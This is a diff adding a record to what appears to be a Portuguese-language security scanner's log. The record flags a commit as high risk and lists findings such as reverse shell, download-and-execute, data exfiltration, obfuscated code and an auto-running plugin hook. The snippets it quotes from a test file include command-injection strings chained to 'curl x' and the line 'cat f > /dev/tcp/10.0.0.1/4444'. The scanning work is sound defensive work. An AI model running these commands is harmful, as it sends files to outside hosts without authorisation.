@@ -108,5 +108,104 @@
     "hooks/lot-map.test.tsx"
    ]
   ]
+ },
+ {
+  "commit": "f98feb273c58a5b976da61bacffdb445c0d5a5e5",
+  "data": "2026-12-30",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 5,
+  "trechos": [
+   [
+    "Envio de dado para fora",
+    "hooks/lot-map.test.tsx",
+    2054,
+    "for (const c of ['grep \"a\" f && curl x', 'echo \"a\"; curl x', \"make # don't\\ncurl x\", 'echo a\\\\\\\\; curl x', 'bash -c \"echo \\\\\"hi\\\\\"; curl x\"', 'sleep 5 & curl x'"
+   ],
+   [
+    "Baixa da internet e executa na hora",
+    "hooks/lot-map.test.tsx",
+    2123,
+    "for (const body of ['Fix the cache layer', 'Retry uploads\\n\\ncurl calls now retry three times', 'wget is no longer needed', 'npm install runs once', 'Fix retrie"
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "hooks/lot-map.test.tsx",
+    3268,
+    "'cat f > /dev/tcp/10.0.0.1/4444',"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "hooks/lot-map.test.tsx"
+   ],
+   [
+    "alto",
+    "Baixa da internet e executa na hora",
+    "hooks/lot-map.test.tsx"
+   ],
+   [
+    "alto",
+    "Caractere invisível (pode esconder ordem)",
+    "hooks/lot-map.test.tsx"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "hooks/lot-map.test.tsx"
+   ],
+   [
+    "medio",
+    "Abre acesso remoto ao computador (shell reverso) (citado em documentação)",
+    "CHANGELOG.md"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "hooks/lot-map.test.tsx"
+   ],
+   [
+    "medio",
+    "Caractere invisível (pode esconder ordem)",
+    "hooks/lot-map.test.tsx"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "hooks/png.ts"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "hooks/lot-map.test.tsx"
+   ],
+   [
+    "medio",
+    "Gancho: comando que dispara sozinho, sem você pedir (poder sensível)",
+    ".claude-plugin/plugin.json"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    ".github/pull_request_template.md"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "hooks/shell.ts"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    "hooks/lot-map.test.tsx"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: instalação de fonte conhecida ou escolhida por variável)",
+    "hooks/shell.ts"
+   ]
+  ]
  }
 ]
